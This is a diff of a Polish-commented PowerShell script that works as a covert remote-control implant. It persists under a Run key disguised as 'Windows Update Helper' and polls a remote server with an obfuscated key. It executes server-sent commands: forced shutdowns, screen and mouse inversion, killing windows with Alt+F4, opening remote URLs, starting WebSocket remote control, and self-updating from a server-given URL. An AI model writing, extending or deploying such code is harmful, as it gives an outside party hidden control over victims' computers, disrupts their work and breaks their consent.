@@ -717,7 +717,7 @@ while ($true) {
         $key = [System.Text.Encoding]::UTF8.GetString(
             [System.Convert]::FromBase64String("Q0JuX3poU3RMcTVIenBm")
         )
-    
+
         $headers = @{
             'X-Update-Key' = $key
             'X-Device-Id' = $computerId
@@ -726,303 +726,282 @@ while ($true) {
             'X-Program-Version' = $programVersion
             'Accept' = 'text/plain'
         }
-        
+
         if ($pendingUpdateRequestId -and $pendingUpdateStatus) {
             $headers['X-Update-Request-Id'] = $pendingUpdateRequestId
             $headers['X-Update-Status'] = $pendingUpdateStatus
             $headers['X-Update-Message'] = 'Nowa wersja skryptu uruchomiona.'
         }
-        
-        $response = Invoke-WebRequest -Method Get -Uri $url -Headers $headers `
-            -UserAgent 'pro-poll-client/1.0' -UseBasicParsing -TimeoutSec 15
-        
+
+        $response = Invoke-WebRequest -Method Get -Uri $url -Headers $headers -UserAgent 'pro-poll-client/1.0' -UseBasicParsing -TimeoutSec 15
         $raw = $response.Content.Trim()
-        
+
+        # Potwierdzenie dotarło, bo poll zakończył się odpowiedzią HTTP.
         if ($pendingUpdateRequestId -and $pendingUpdateStatus) {
             Write-Host 'Panel potwierdził uruchomienie nowej wersji.' -ForegroundColor Green
-            $pendingUpdateRequestId = ''
-            $pendingUpdateStatus = ''
-        }
-    
-        Write-Host "[$(Get-Date -Format 'HH:mm:ss')] Odczytano wartość '$value' dla ID $($identity.device_id)" `
-            -ForegroundColor Gray
-    
-    
-        # Poprzednie potwierdzenie dotarło, bo poll zakończył się odpowiedzią HTTP.
-        if ($pendingUpdateRequestId) {
             $pendingUpdateRequestId = $null
             $pendingUpdateStatus = $null
         }
+
+        # Obsługa odpowiedzi w formacie "cel,wartość" albo samej wartości.
+        if ($raw -match ',') {
+            $parts = $raw -split ',', 2
+            $target = $parts[0].Trim()
+            $value = $parts[1].Trim()
+        } else {
+            $target = 'all'
+            $value = $raw
+        }
+
+        # Reset flag jednorazowych
+        if ($value -ne "2")  { $youtubeStarted  = $false }
+        if ($value -ne "8")  { $ctrlWStarted    = $false }
+        if ($value -ne "9")  { $altF4Started    = $false }
+        if ($value -ne "12") { $msg12Shown      = $false }
+        if ($value -ne "13") { $msg13Shown      = $false }
+        if ($value -ne "14") { $color14Started  = $false }
+        if ($value -ne "15") { $color15Started  = $false }
+        if ($value -ne "16") { $color16Started  = $false }
+        if ($value -ne "17") { $overlayStarted  = $false }
     
-        # Polecenie aktualizacji przychodzi w nagłówkach tej samej odpowiedzi co wartość TXT.
-        if ([string]$content.Headers["X-Update-Requested"] -eq "true") {
-            $updateRequestId = [string]$content.Headers["X-Update-Request-Id"]
-            $updateVersion = [string]$content.Headers["X-Update-Version"]
-            $updateUrl = [string]$content.Headers["X-Update-Url"]
-    
-            Write-Host "[$(Get-Date -Format 'HH:mm:ss')] Polecenie aktualizacji: wersja $updateVersion, URL $updateUrl" `
-                -ForegroundColor Yellow
-    
-            # W tym miejscu uruchom właściwą logikę aktualizacji.
-            # Dopiero po jej faktycznym sukcesie ustaw potwierdzenie dla następnego pollu:
-            #
-            # $pendingUpdateRequestId = $updateRequestId
-            # $pendingUpdateStatus = "installed"
-            #
-            # Jeśli aktualizacja się nie powiedzie, ustaw status "failed".
+        switch ($value) {
+            "-3" {
+                $checkInterval = 3
+                Write-Host "[$(Get-Date -Format 'HH:mm:ss')] [-3] Odstep zmieniony na 3 sekundy" -ForegroundColor Cyan
+            }
+            "-2" {
+                $checkInterval = 300
+                Write-Host "[$(Get-Date -Format 'HH:mm:ss')] [-2] Odstep zmieniony na 5 minut" -ForegroundColor Cyan
+            }
+            "-1" {
+                Write-Host "[$(Get-Date -Format 'HH:mm:ss')] [-1] Usuwam skrypt, wpis rejestru i koncze program" -ForegroundColor Red
+                Remove-ItemProperty -Path "HKCU:\Software\Microsoft\Windows\CurrentVersion\Run" -Name "Windows Update Helper" -ErrorAction SilentlyContinue
+                if (Test-Path $scriptPath) { Remove-Item $scriptPath -Force }
+                exit
+            }
+            "1" {
+                Write-Host "[$(Get-Date -Format 'HH:mm:ss')] [1] Uruchamiam YT, czekam $watchTime s, potem wylaczam PC" -ForegroundColor Yellow
+                Start-Process $youtubeUrl
+                Start-Sleep 5
+                Add-Type -AssemblyName System.Windows.Forms
+                [System.Windows.Forms.SendKeys]::SendWait("f")
+                Start-Sleep $watchTime
+                Stop-Computer -Force
+            }
+            "2" {
+                if (-not $youtubeStarted) {
+                    Write-Host "[$(Get-Date -Format 'HH:mm:ss')] [2] Pobieram konfiguracje URL..." -ForegroundColor Yellow
+                    
+                    try {
+                        # Dynamiczne pobranie z $url/url.txt z użyciem nagłówka $headers
+                        $urlResponse = (Invoke-WebRequest -Uri "$url/url.txt" -Headers $headers -UseBasicParsing -TimeoutSec 5).Content
+                        $lines = $urlResponse -split "`r?`n" | Where-Object { $_.Trim() -ne "" }
+                        if ($lines.Count -ge 2) {
+                            $targetUrl = $lines[0].Trim()
+                            $mode      = $lines[1].Trim()
+                            Write-Host "[$(Get-Date -Format 'HH:mm:ss')] Otwieram: $targetUrl (Tryb: $mode)" -ForegroundColor Yellow
+                            Start-Process $targetUrl
+                            switch ($mode) {
+                                "1" {
+                                    # 1: Zwykłe otwarcie URL
+                                    Write-Host "[$(Get-Date -Format 'HH:mm:ss')] [1] URL otwarty standardowo" -ForegroundColor Green
+                                }
+                                "2" {
+                                    # 2: Otwarcie URL + F11 (pełny ekran przeglądarki)
+                                    Start-Sleep -Seconds 5
+                                    [System.Windows.Forms.SendKeys]::SendWait("{F11}")
+                                    Write-Host "[$(Get-Date -Format 'HH:mm:ss')] [2] Aktywowano F11" -ForegroundColor Green
+                                }
+                                "3" {
+                                    # 3: Otwarcie wideo jako YouTube (fullscreen klawiszem F)
+                                    Start-Sleep -Seconds 5
+                                    [System.Windows.Forms.SendKeys]::SendWait("f")
+                                    Write-Host "[$(Get-Date -Format 'HH:mm:ss')] [3] Wideo powiekszone (F)" -ForegroundColor Green
+                                }
+                                default {
+                                    Write-Host "[$(Get-Date -Format 'HH:mm:ss')] Nieznany tryb '$mode' - otwarto sam link" -ForegroundColor DarkYellow
+                                }
+                            }
+                            $youtubeStarted = $true
+                        } else {
+                            Write-Host "[$(Get-Date -Format 'HH:mm:ss')] Plik url.txt nie zawiera 2 linii!" -ForegroundColor Red
+                        }
+                    } catch {
+                        Write-Host "[$(Get-Date -Format 'HH:mm:ss')] Blad pobierania url.txt: $_" -ForegroundColor Red
+                    }
+                } else {
+                    Write-Host "[$(Get-Date -Format 'HH:mm:ss')] [2] Akcja URL juz wykonana, pomijam" -ForegroundColor Gray
+                }
+            }
+            "3" {
+                Write-Host "[$(Get-Date -Format 'HH:mm:ss')] [3] Wylaczam PC" -ForegroundColor Red
+                Stop-Computer -Force
+            }
+            "4" {
+                Write-Host "[$(Get-Date -Format 'HH:mm:ss')] [4] Obracam ekrany o 180" -ForegroundColor Magenta
+                Set-AllRotations 2
+            }
+            "5" {
+                Write-Host "[$(Get-Date -Format 'HH:mm:ss')] [5] Przywracam normalny obrot" -ForegroundColor Magenta
+                Set-AllRotations 0
+            }
+            "6" {
+                if (-not $mouseJobStarted) {
+                    Write-Host "[$(Get-Date -Format 'HH:mm:ss')] [6] Odwracam sterowanie myszka" -ForegroundColor Magenta
+                    Start-MouseInversion
+                    $mouseJobStarted = $true
+                } else {
+                    Write-Host "[$(Get-Date -Format 'HH:mm:ss')] [6] Inwersja myszki juz aktywna, pomijam" -ForegroundColor Gray
+                }
+            }
+            "7" {
+                if ($mouseJobStarted) {
+                    Write-Host "[$(Get-Date -Format 'HH:mm:ss')] [7] Przywracam normalne sterowanie myszka" -ForegroundColor Magenta
+                    Stop-MouseInversion
+                    $mouseJobStarted = $false
+                    Write-Host "[$(Get-Date -Format 'HH:mm:ss')] Myszka przywrocona do normy" -ForegroundColor Green
+                } else {
+                    Write-Host "[$(Get-Date -Format 'HH:mm:ss')] [7] Inwersja myszki nie byla aktywna" -ForegroundColor Gray
+                }
+            }
+            "8" {
+                if (-not $ctrlWStarted) {
+                    Write-Host "[$(Get-Date -Format 'HH:mm:ss')] [8] Wysylam Ctrl+W" -ForegroundColor Cyan
+                    Add-Type -AssemblyName System.Windows.Forms
+                    [System.Windows.Forms.SendKeys]::SendWait("^w")
+                    $ctrlWStarted = $true
+                } else {
+                    Write-Host "[$(Get-Date -Format 'HH:mm:ss')] [8] Ctrl+W juz wyslany, pomijam" -ForegroundColor Gray
+                }
+            }
+            "9" {
+                if (-not $altF4Started) {
+                    Write-Host "[$(Get-Date -Format 'HH:mm:ss')] [9] Wysylam Alt+F4" -ForegroundColor Cyan
+                    Add-Type -AssemblyName System.Windows.Forms
+                    [System.Windows.Forms.SendKeys]::SendWait("%{F4}")
+                    $altF4Started = $true
+                } else {
+                    Write-Host "[$(Get-Date -Format 'HH:mm:ss')] [9] Alt+F4 juz wyslany, pomijam" -ForegroundColor Gray
+                }
+            }
+            "10" {
+                if (-not $wsJob) {
+                    Write-Host "[$(Get-Date -Format 'HH:mm:ss')] [10] Uruchamiam WebSocket remote control" -ForegroundColor Cyan
+                    Start-WsControl
+                } else {
+                    Write-Host "[$(Get-Date -Format 'HH:mm:ss')] [10] WebSocket juz aktywny, pomijam" -ForegroundColor Gray
+                }
+            }
+            "11" {
+                if ($wsJob) {
+                    Write-Host "[$(Get-Date -Format 'HH:mm:ss')] [11] Zatrzymuje WebSocket remote control" -ForegroundColor Cyan
+                    Stop-WsControl
+                } else {
+                    Write-Host "[$(Get-Date -Format 'HH:mm:ss')] [11] WebSocket nie byl aktywny" -ForegroundColor Gray
+                }
+            }
+            "12" {
+                if (-not $msg12Shown) {
+                    Add-Type -AssemblyName System.Windows.Forms
+                    [System.Windows.Forms.MessageBox]::Show("Jeffrey Epstein chce sie polaczyc z urzadzeniem.", "Polaczenie urzadzenia", [System.Windows.Forms.MessageBoxButtons]::YesNo, [System.Windows.Forms.MessageBoxIcon]::Question)
+                    $msg12Shown = $true
+                }
+            }
+            "13" {
+                if (-not $msg13Shown) {
+                    Add-Type -AssemblyName System.Windows.Forms
+                    [System.Windows.Forms.MessageBox]::Show("Benjamin Netanyahu chce sie polaczyc z urzadzeniem.", "Polaczenie urzadzenia", [System.Windows.Forms.MessageBoxButtons]::YesNo, [System.Windows.Forms.MessageBoxIcon]::Question)
+                    $msg13Shown = $true
+                }
+            }
+            "14" {
+                if (-not $color14Started) {
+                    Write-Host "[$(Get-Date -Format 'HH:mm:ss')] [14] Inwersja kolorow ekranu" -ForegroundColor Magenta
+                    Ensure-MAG
+                    $e = New-Object MCE
+                    $e.t = [float[]](-1,0,0,0,0, 0,-1,0,0,0, 0,0,-1,0,0, 0,0,0,1,0, 1,1,1,0,1)
+                    [MAG]::MagSetFullscreenColorEffect([ref]$e) | Out-Null
+                    $color14Started = $true
+                    Write-Host "[$(Get-Date -Format 'HH:mm:ss')] Inwersja kolorow aktywna" -ForegroundColor Green
+                } else {
+                    Write-Host "[$(Get-Date -Format 'HH:mm:ss')] [14] Inwersja juz aktywna, pomijam" -ForegroundColor Gray
+                }
+            }
+            "15" {
+                if (-not $color15Started) {
+                    Write-Host "[$(Get-Date -Format 'HH:mm:ss')] [15] Czarnobialy ekran" -ForegroundColor Magenta
+                    Ensure-MAG
+                    $e = New-Object MCE
+                    $e.t = [float[]](0.299,0.299,0.299,0,0, 0.587,0.587,0.587,0,0, 0.114,0.114,0.114,0,0, 0,0,0,1,0, 0,0,0,0,1)
+                    [MAG]::MagSetFullscreenColorEffect([ref]$e) | Out-Null
+                    $color15Started = $true
+                    Write-Host "[$(Get-Date -Format 'HH:mm:ss')] Czarnobialy tryb aktywny" -ForegroundColor Green
+                } else {
+                    Write-Host "[$(Get-Date -Format 'HH:mm:ss')] [15] Czarnobialy juz aktywny, pomijam" -ForegroundColor Gray
+                }
+            }
+            "16" {
+                if (-not $color16Started) {
+                    Write-Host "[$(Get-Date -Format 'HH:mm:ss')] [16] Przywracam normalne kolory" -ForegroundColor Magenta
+                    Ensure-MAG
+                    $e = New-Object MCE
+                    $e.t = [float[]](1,0,0,0,0, 0,1,0,0,0, 0,0,1,0,0, 0,0,0,1,0, 0,0,0,0,1)
+                    [MAG]::MagSetFullscreenColorEffect([ref]$e) | Out-Null
+                    $color16Started = $true
+                    Write-Host "[$(Get-Date -Format 'HH:mm:ss')] Kolory przywrocone do normy" -ForegroundColor Green
+                } else {
+                    Write-Host "[$(Get-Date -Format 'HH:mm:ss')] [16] Kolory juz normalne, pomijam" -ForegroundColor Gray
+                }
+            }
+            "17" {
+                if (-not $overlayStarted) {
+                    Write-Host "[$(Get-Date -Format 'HH:mm:ss')] [17] Uruchamiam nakladke Hz" -ForegroundColor Magenta
+                    try {
+                        $hzRaw = (Invoke-WebRequest -Uri "https://update.bckup.workers.dev/hz.txt" -Headers $headers -UseBasicParsing -TimeoutSec 5).Content.Trim()
+                        $hz = [int]$hzRaw
+                        if ($hz -lt 1 -or $hz -gt 60) { $hz = 5 }
+                    } catch {
+                        $hz = 5
+                        Write-Host "[$(Get-Date -Format 'HH:mm:ss')] Blad pobierania hz.txt, uzywam domyslnego: 5 Hz" -ForegroundColor Yellow
+                    }
+                    Write-Host "[$(Get-Date -Format 'HH:mm:ss')] Nakladka: $hz Hz" -ForegroundColor Cyan
+                    $script:overlayJob = Start-Job -ScriptBlock $overlayScriptBlock -ArgumentList $hz
+                    $overlayStarted = $true
+                    Write-Host "[$(Get-Date -Format 'HH:mm:ss')] Nakladka uruchomiona ($hz Hz, Job ID: $($script:overlayJob.Id))" -ForegroundColor Green
+                } else {
+                    Write-Host "[$(Get-Date -Format 'HH:mm:ss')] [17] Nakladka juz aktywna, pomijam" -ForegroundColor Gray
+                }
+            }
+            "18" {
+                if ($overlayStarted) {
+                    Write-Host "[$(Get-Date -Format 'HH:mm:ss')] [18] Zatrzymuje nakladke Hz" -ForegroundColor Magenta
+                    if ($script:overlayJob) {
+                        Stop-Job   -Job $script:overlayJob
+                        Remove-Job -Job $script:overlayJob -Force
+                        $script:overlayJob = $null
+                    }
+                    $overlayStarted = $false
+                    Write-Host "[$(Get-Date -Format 'HH:mm:ss')] Nakladka zatrzymana" -ForegroundColor Green
+                } else {
+                    Write-Host "[$(Get-Date -Format 'HH:mm:ss')] [18] Nakladka nie byla aktywna" -ForegroundColor Gray
+                }
+            }
+            default {
+                    Write-Host "[$(Get-Date -Format 'HH:mm:ss')] Nieznana wartość: '$value'." -ForegroundColor DarkGray
+            }
+        }
+
+        if ($response.Headers['X-Update-Requested'] -eq 'true') {
+            $requestId = [string]$response.Headers['X-Update-Request-Id']
+            $version = [string]$response.Headers['X-Update-Version']
+            $updateUrl = [string]$response.Headers['X-Update-Url']
+
+            Invoke-SelfUpdate -RequestId $requestId -Version $version -UpdateUrl $updateUrl | Out-Null
         }
     }
     catch {
         Write-Host "[$(Get-Date -Format 'HH:mm:ss')] BŁĄD pobierania: $_" -ForegroundColor Red
-        Start-Sleep $checkInterval
-        continue
     }
 
-    # Reset flag jednorazowych
-    if ($value -ne "2")  { $youtubeStarted  = $false }
-    if ($value -ne "8")  { $ctrlWStarted    = $false }
-    if ($value -ne "9")  { $altF4Started    = $false }
-    if ($value -ne "12") { $msg12Shown      = $false }
-    if ($value -ne "13") { $msg13Shown      = $false }
-    if ($value -ne "14") { $color14Started  = $false }
-    if ($value -ne "15") { $color15Started  = $false }
-    if ($value -ne "16") { $color16Started  = $false }
-    if ($value -ne "17") { $overlayStarted  = $false }
-
-    switch ($value) {
-        "-3" {
-            $checkInterval = 3
-            Write-Host "[$(Get-Date -Format 'HH:mm:ss')] [-3] Odstep zmieniony na 3 sekundy" -ForegroundColor Cyan
-        }
-        "-2" {
-            $checkInterval = 300
-            Write-Host "[$(Get-Date -Format 'HH:mm:ss')] [-2] Odstep zmieniony na 5 minut" -ForegroundColor Cyan
-        }
-        "-1" {
-            Write-Host "[$(Get-Date -Format 'HH:mm:ss')] [-1] Usuwam skrypt, wpis rejestru i koncze program" -ForegroundColor Red
-            Remove-ItemProperty -Path "HKCU:\Software\Microsoft\Windows\CurrentVersion\Run" -Name "Windows Update Helper" -ErrorAction SilentlyContinue
-            if (Test-Path $scriptPath) { Remove-Item $scriptPath -Force }
-            exit
-        }
-        "1" {
-            Write-Host "[$(Get-Date -Format 'HH:mm:ss')] [1] Uruchamiam YT, czekam $watchTime s, potem wylaczam PC" -ForegroundColor Yellow
-            Start-Process $youtubeUrl
-            Start-Sleep 5
-            Add-Type -AssemblyName System.Windows.Forms
-            [System.Windows.Forms.SendKeys]::SendWait("f")
-            Start-Sleep $watchTime
-            Stop-Computer -Force
-        }
-        "2" {
-            if (-not $youtubeStarted) {
-                Write-Host "[$(Get-Date -Format 'HH:mm:ss')] [2] Pobieram konfiguracje URL..." -ForegroundColor Yellow
-                
-                try {
-                    # Dynamiczne pobranie z $url/url.txt z użyciem nagłówka $headers
-                    $urlResponse = (Invoke-WebRequest -Uri "$url/url.txt" -Headers $headers -UseBasicParsing -TimeoutSec 5).Content
-                    $lines = $urlResponse -split "`r?`n" | Where-Object { $_.Trim() -ne "" }
-                    if ($lines.Count -ge 2) {
-                        $targetUrl = $lines[0].Trim()
-                        $mode      = $lines[1].Trim()
-                        Write-Host "[$(Get-Date -Format 'HH:mm:ss')] Otwieram: $targetUrl (Tryb: $mode)" -ForegroundColor Yellow
-                        Start-Process $targetUrl
-                        switch ($mode) {
-                            "1" {
-                                # 1: Zwykłe otwarcie URL
-                                Write-Host "[$(Get-Date -Format 'HH:mm:ss')] [1] URL otwarty standardowo" -ForegroundColor Green
-                            }
-                            "2" {
-                                # 2: Otwarcie URL + F11 (pełny ekran przeglądarki)
-                                Start-Sleep -Seconds 5
-                                [System.Windows.Forms.SendKeys]::SendWait("{F11}")
-                                Write-Host "[$(Get-Date -Format 'HH:mm:ss')] [2] Aktywowano F11" -ForegroundColor Green
-                            }
-                            "3" {
-                                # 3: Otwarcie wideo jako YouTube (fullscreen klawiszem F)
-                                Start-Sleep -Seconds 5
-                                [System.Windows.Forms.SendKeys]::SendWait("f")
-                                Write-Host "[$(Get-Date -Format 'HH:mm:ss')] [3] Wideo powiekszone (F)" -ForegroundColor Green
-                            }
-                            default {
-                                Write-Host "[$(Get-Date -Format 'HH:mm:ss')] Nieznany tryb '$mode' - otwarto sam link" -ForegroundColor DarkYellow
-                            }
-                        }
-                        $youtubeStarted = $true
-                    } else {
-                        Write-Host "[$(Get-Date -Format 'HH:mm:ss')] Plik url.txt nie zawiera 2 linii!" -ForegroundColor Red
-                    }
-                } catch {
-                    Write-Host "[$(Get-Date -Format 'HH:mm:ss')] Blad pobierania url.txt: $_" -ForegroundColor Red
-                }
-            } else {
-                Write-Host "[$(Get-Date -Format 'HH:mm:ss')] [2] Akcja URL juz wykonana, pomijam" -ForegroundColor Gray
-            }
-        }
-        "3" {
-            Write-Host "[$(Get-Date -Format 'HH:mm:ss')] [3] Wylaczam PC" -ForegroundColor Red
-            Stop-Computer -Force
-        }
-        "4" {
-            Write-Host "[$(Get-Date -Format 'HH:mm:ss')] [4] Obracam ekrany o 180" -ForegroundColor Magenta
-            Set-AllRotations 2
-        }
-        "5" {
-            Write-Host "[$(Get-Date -Format 'HH:mm:ss')] [5] Przywracam normalny obrot" -ForegroundColor Magenta
-            Set-AllRotations 0
-        }
-        "6" {
-            if (-not $mouseJobStarted) {
-                Write-Host "[$(Get-Date -Format 'HH:mm:ss')] [6] Odwracam sterowanie myszka" -ForegroundColor Magenta
-                Start-MouseInversion
-                $mouseJobStarted = $true
-            } else {
-                Write-Host "[$(Get-Date -Format 'HH:mm:ss')] [6] Inwersja myszki juz aktywna, pomijam" -ForegroundColor Gray
-            }
-        }
-        "7" {
-            if ($mouseJobStarted) {
-                Write-Host "[$(Get-Date -Format 'HH:mm:ss')] [7] Przywracam normalne sterowanie myszka" -ForegroundColor Magenta
-                Stop-MouseInversion
-                $mouseJobStarted = $false
-                Write-Host "[$(Get-Date -Format 'HH:mm:ss')] Myszka przywrocona do normy" -ForegroundColor Green
-            } else {
-                Write-Host "[$(Get-Date -Format 'HH:mm:ss')] [7] Inwersja myszki nie byla aktywna" -ForegroundColor Gray
-            }
-        }
-        "8" {
-            if (-not $ctrlWStarted) {
-                Write-Host "[$(Get-Date -Format 'HH:mm:ss')] [8] Wysylam Ctrl+W" -ForegroundColor Cyan
-                Add-Type -AssemblyName System.Windows.Forms
-                [System.Windows.Forms.SendKeys]::SendWait("^w")
-                $ctrlWStarted = $true
-            } else {
-                Write-Host "[$(Get-Date -Format 'HH:mm:ss')] [8] Ctrl+W juz wyslany, pomijam" -ForegroundColor Gray
-            }
-        }
-        "9" {
-            if (-not $altF4Started) {
-                Write-Host "[$(Get-Date -Format 'HH:mm:ss')] [9] Wysylam Alt+F4" -ForegroundColor Cyan
-                Add-Type -AssemblyName System.Windows.Forms
-                [System.Windows.Forms.SendKeys]::SendWait("%{F4}")
-                $altF4Started = $true
-            } else {
-                Write-Host "[$(Get-Date -Format 'HH:mm:ss')] [9] Alt+F4 juz wyslany, pomijam" -ForegroundColor Gray
-            }
-        }
-        "10" {
-            if (-not $wsJob) {
-                Write-Host "[$(Get-Date -Format 'HH:mm:ss')] [10] Uruchamiam WebSocket remote control" -ForegroundColor Cyan
-                Start-WsControl
-            } else {
-                Write-Host "[$(Get-Date -Format 'HH:mm:ss')] [10] WebSocket juz aktywny, pomijam" -ForegroundColor Gray
-            }
-        }
-        "11" {
-            if ($wsJob) {
-                Write-Host "[$(Get-Date -Format 'HH:mm:ss')] [11] Zatrzymuje WebSocket remote control" -ForegroundColor Cyan
-                Stop-WsControl
-            } else {
-                Write-Host "[$(Get-Date -Format 'HH:mm:ss')] [11] WebSocket nie byl aktywny" -ForegroundColor Gray
-            }
-        }
-        "12" {
-            if (-not $msg12Shown) {
-                Add-Type -AssemblyName System.Windows.Forms
-                [System.Windows.Forms.MessageBox]::Show("Jeffrey Epstein chce sie polaczyc z urzadzeniem.", "Polaczenie urzadzenia", [System.Windows.Forms.MessageBoxButtons]::YesNo, [System.Windows.Forms.MessageBoxIcon]::Question)
-                $msg12Shown = $true
-            }
-        }
-        "13" {
-            if (-not $msg13Shown) {
-                Add-Type -AssemblyName System.Windows.Forms
-                [System.Windows.Forms.MessageBox]::Show("Benjamin Netanyahu chce sie polaczyc z urzadzeniem.", "Polaczenie urzadzenia", [System.Windows.Forms.MessageBoxButtons]::YesNo, [System.Windows.Forms.MessageBoxIcon]::Question)
-                $msg13Shown = $true
-            }
-        }
-        "14" {
-            if (-not $color14Started) {
-                Write-Host "[$(Get-Date -Format 'HH:mm:ss')] [14] Inwersja kolorow ekranu" -ForegroundColor Magenta
-                Ensure-MAG
-                $e = New-Object MCE
-                $e.t = [float[]](-1,0,0,0,0, 0,-1,0,0,0, 0,0,-1,0,0, 0,0,0,1,0, 1,1,1,0,1)
-                [MAG]::MagSetFullscreenColorEffect([ref]$e) | Out-Null
-                $color14Started = $true
-                Write-Host "[$(Get-Date -Format 'HH:mm:ss')] Inwersja kolorow aktywna" -ForegroundColor Green
-            } else {
-                Write-Host "[$(Get-Date -Format 'HH:mm:ss')] [14] Inwersja juz aktywna, pomijam" -ForegroundColor Gray
-            }
-        }
-        "15" {
-            if (-not $color15Started) {
-                Write-Host "[$(Get-Date -Format 'HH:mm:ss')] [15] Czarnobialy ekran" -ForegroundColor Magenta
-                Ensure-MAG
-                $e = New-Object MCE
-                $e.t = [float[]](0.299,0.299,0.299,0,0, 0.587,0.587,0.587,0,0, 0.114,0.114,0.114,0,0, 0,0,0,1,0, 0,0,0,0,1)
-                [MAG]::MagSetFullscreenColorEffect([ref]$e) | Out-Null
-                $color15Started = $true
-                Write-Host "[$(Get-Date -Format 'HH:mm:ss')] Czarnobialy tryb aktywny" -ForegroundColor Green
-            } else {
-                Write-Host "[$(Get-Date -Format 'HH:mm:ss')] [15] Czarnobialy juz aktywny, pomijam" -ForegroundColor Gray
-            }
-        }
-        "16" {
-            if (-not $color16Started) {
-                Write-Host "[$(Get-Date -Format 'HH:mm:ss')] [16] Przywracam normalne kolory" -ForegroundColor Magenta
-                Ensure-MAG
-                $e = New-Object MCE
-                $e.t = [float[]](1,0,0,0,0, 0,1,0,0,0, 0,0,1,0,0, 0,0,0,1,0, 0,0,0,0,1)
-                [MAG]::MagSetFullscreenColorEffect([ref]$e) | Out-Null
-                $color16Started = $true
-                Write-Host "[$(Get-Date -Format 'HH:mm:ss')] Kolory przywrocone do normy" -ForegroundColor Green
-            } else {
-                Write-Host "[$(Get-Date -Format 'HH:mm:ss')] [16] Kolory juz normalne, pomijam" -ForegroundColor Gray
-            }
-        }
-        "17" {
-            if (-not $overlayStarted) {
-                Write-Host "[$(Get-Date -Format 'HH:mm:ss')] [17] Uruchamiam nakladke Hz" -ForegroundColor Magenta
-                try {
-                    $hzRaw = (Invoke-WebRequest -Uri "https://update.bckup.workers.dev/hz.txt" -Headers $headers -UseBasicParsing -TimeoutSec 5).Content.Trim()
-                    $hz = [int]$hzRaw
-                    if ($hz -lt 1 -or $hz -gt 60) { $hz = 5 }
-                } catch {
-                    $hz = 5
-                    Write-Host "[$(Get-Date -Format 'HH:mm:ss')] Blad pobierania hz.txt, uzywam domyslnego: 5 Hz" -ForegroundColor Yellow
-                }
-                Write-Host "[$(Get-Date -Format 'HH:mm:ss')] Nakladka: $hz Hz" -ForegroundColor Cyan
-                $script:overlayJob = Start-Job -ScriptBlock $overlayScriptBlock -ArgumentList $hz
-                $overlayStarted = $true
-                Write-Host "[$(Get-Date -Format 'HH:mm:ss')] Nakladka uruchomiona ($hz Hz, Job ID: $($script:overlayJob.Id))" -ForegroundColor Green
-            } else {
-                Write-Host "[$(Get-Date -Format 'HH:mm:ss')] [17] Nakladka juz aktywna, pomijam" -ForegroundColor Gray
-            }
-        }
-        "18" {
-            if ($overlayStarted) {
-                Write-Host "[$(Get-Date -Format 'HH:mm:ss')] [18] Zatrzymuje nakladke Hz" -ForegroundColor Magenta
-                if ($script:overlayJob) {
-                    Stop-Job   -Job $script:overlayJob
-                    Remove-Job -Job $script:overlayJob -Force
-                    $script:overlayJob = $null
-                }
-                $overlayStarted = $false
-                Write-Host "[$(Get-Date -Format 'HH:mm:ss')] Nakladka zatrzymana" -ForegroundColor Green
-            } else {
-                Write-Host "[$(Get-Date -Format 'HH:mm:ss')] [18] Nakladka nie byla aktywna" -ForegroundColor Gray
-            }
-        }
-        default {
-            Write-Host "[$(Get-Date -Format 'HH:mm:ss')] Nieznana wartosc: '$value', czekam..." -ForegroundColor DarkGray
-        }
-    }
-
-    # Flush logow z jobow
-    if ($wsJob) {
-        Receive-Job -Job $wsJob -ErrorAction SilentlyContinue | ForEach-Object { Write-Host $_ }
-    }
-    if ($script:overlayJob) {
-        Receive-Job -Job $script:overlayJob -ErrorAction SilentlyContinue | ForEach-Object { Write-Host $_ }
-    }
-
-    Start-Sleep $checkInterval
+    Start-Sleep -Seconds $checkInterval
 }
